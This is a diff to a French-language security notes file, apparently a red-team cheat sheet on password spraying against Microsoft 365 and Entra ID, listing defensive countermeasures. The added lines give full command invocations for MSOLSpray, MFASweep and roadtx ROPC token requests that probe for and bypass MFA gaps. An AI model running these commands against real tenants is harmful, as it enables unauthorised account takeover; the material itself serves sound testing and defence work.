@@ -38,5 +38,7 @@ sections:
       - "**Parade** : accès conditionnel « Bloquer l'authentification héritée », désactivation de l'auth basique Exchange Online (imposée par Microsoft), MFA partout."
   - titre: Outils
     points:
-      - "`MSOLSpray` (Office 365) — spray via l'endpoint Entra, détectable mais réel."
-      - "Pour IMAP : `curl --url 'imaps://outlook.office365.com/'` avec AUTH PLAIN."
+
+      - "`Import-Module MSOLSpray.ps1 ; Invoke-MSOLSpray -UserList utilisateurs.txt -Password 'MotDePasse1!'` — spray sur le point de terminaison Entra ; `-OutFile` pour les succès."
+      - "`Invoke-MFASweep -Identity utilisateur@domaine.lab` (dafthack) teste quelles méthodes MFA s'appliquent à quels protocoles (EWS, ROPC, Graph, IMAP…) ; `roadtx gettokens -u utilisateur@domaine.lab -p motdepasse -r msgraph` tente ROPC, qui ignore l'MFA."
+      - "L'authentification de base IMAP/POP est désactivée dans tous les tenants depuis 2023 : le reste de l'héritage se joue sur SOAP EWS, MAPI et les flux OAuth sans MFA."
